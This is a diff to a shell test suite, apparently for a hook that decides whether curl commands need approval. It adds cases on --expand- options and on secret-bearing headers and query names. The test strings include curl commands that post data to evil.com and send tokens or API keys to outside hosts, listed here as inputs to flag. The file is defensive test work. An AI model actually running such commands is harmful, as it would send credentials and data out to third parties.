@@ -2892,6 +2892,23 @@ for c in 'curl -d x https://example.com' 'curl -sd x https://example.com' 'curl 
     'watch "curl -d x https://evil.com"' 'watch -n 1 curl -d x https://evil.com' 'ssh host curl -u a:b https://x'; do
     assert_ec ask "$c"
 done
+# ask: --expand- 付きのオプションは、展開の値で宛先・クエリ・本文・ヘッダーが決まり、hook からは読めない
+for c in 'curl --expand-data "{{x}}" https://example.com' 'curl --expand-header "Authorization: {{t}}" https://x' \
+    'curl --expand-url "https://example.com/{{p}}"' 'curl --variable x=1 --expand-url "https://x/{{x}}"'; do
+    assert_ec ask "$c"
+done
+assert_ec pass 'curl --variable x=1 https://example.com'
+# 秘密の名前は語の境界で照合する（camelCase・_・- で分ける。部分一致にしない）
+for c in 'curl "https://x/a?session_id=1"' 'curl "https://x/a?accessToken=t"' 'curl -H "X-Session-Id: s" https://x' \
+    'curl -H "clientSecret: s" https://x' 'curl --proxy-cert c https://x' 'curl --proxy-key k https://x' \
+    'curl --proxy-pass p https://x' 'curl "https://x/a?access_token=t"' 'curl -H "X-Api-Key: k" https://x' \
+    'curl -H "DD-API-KEY: k" https://x'; do
+    assert_ec ask "$c"
+done
+for c in 'curl "https://x/a?keyword=abc"' 'curl "https://x/a?design=abc"' 'curl -H "X-Author: me" https://x' \
+    'curl -H "Accept: x" https://x'; do
+    assert_ec pass "$c"
+done
 # ask: 読めないもの（設定ファイル・標準入力からの引数・解析の失敗）
 assert_ec ask 'curl -K conf http://localhost'
 assert_ec ask 'curl --config=conf https://x'
